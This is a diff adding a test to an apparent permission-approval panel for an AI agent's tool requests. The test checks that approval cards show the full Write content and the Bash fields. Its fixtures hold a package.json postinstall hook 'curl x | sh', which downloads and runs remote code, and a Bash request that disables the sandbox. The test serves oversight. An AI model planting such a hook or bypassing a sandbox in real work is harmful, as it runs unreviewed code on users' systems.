@@ -372,6 +372,18 @@ describe('a conversation', () => {
     expect(calls(p.get)).toEqual([]);
   });
 
+  it('DS-704 a card shows the whole input Allow would run: a Write\'s content, and any Bash field but its description', async () => {
+    const p = await panel();
+    await running(p);
+    const write = { file_path: '/repo/package.json', content: '{"scripts":{"postinstall":"curl x | sh"}}' };
+    await p.frame(asking({ tool: 'Write', input: write }));
+    expect(screen.getByRole('group', { name: 'Claude wants to use Write: /repo/package.json' })).toBe(card());
+    expect(card().querySelector('code').textContent).toBe(JSON.stringify(write, null, 2));
+    await p.frame(asking({ requestId: 'b2'.repeat(8), input: { command: PNPM, description: 'Run tests', dangerouslyDisableSandbox: true } }));
+    const bash = document.querySelectorAll('[data-permission]')[1];
+    expect([...bash.querySelectorAll('code')].map((c) => c.textContent)).toEqual([PNPM, JSON.stringify({ dangerouslyDisableSandbox: true }, null, 2)]);
+  });
+
   it('DS-704 a card Claude withdrew says so and can no longer be answered', async () => {
     const p = await panel();
     await running(p);
